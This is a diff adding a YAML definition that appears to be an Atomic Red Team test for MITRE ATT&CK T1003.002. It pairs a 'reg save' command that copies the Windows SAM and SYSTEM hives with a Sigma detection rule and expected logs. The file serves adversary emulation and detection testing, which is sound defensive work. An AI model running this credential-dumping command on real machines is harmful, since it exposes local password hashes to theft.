@@ -1,0 +1,26 @@
+id: T1003.002
+name: SAM Database Copy (reg save)
+tactic: credential_access
+platform: windows
+risk_level: High
+description: 'Atomic Red Team test: SAM Database Copy (reg save). MITRE ATT&CK T1003.002 - Credential Access.'
+mitre_attack:
+  tactic: Credential Access
+  tactic_id: TA0006
+  technique: SAM Database Copy (reg save)
+  subtechnique: '002'
+atomic_tests:
+- name: SAM Database Copy (reg save)
+  command: reg save HKLM\SAM %temp%\sam.hiv && reg save HKLM\SYSTEM %temp%\system.hiv
+  cleanup: del %temp%\sam.hiv %temp%\system.hiv
+  elevation_required: true
+  supported_platforms:
+  - windows
+detection:
+  sigma_rule: "title: SAM Database Copy (reg save)\nlogsource:\n  category: process_creation\n  product: windows\ndetection:\n  selection:\n    Image|endswith: '\\reg.exe'\n    CommandLine|contains: 'save\
+    \ HKLM\\\\SAM'\n  condition: selection\n"
+  expected_logs:
+  - source: Security
+    event_id: 4688
+    description: Process creation event for SAM Database Copy (reg save)
+demo_output: SAM and SYSTEM hives exported via reg save
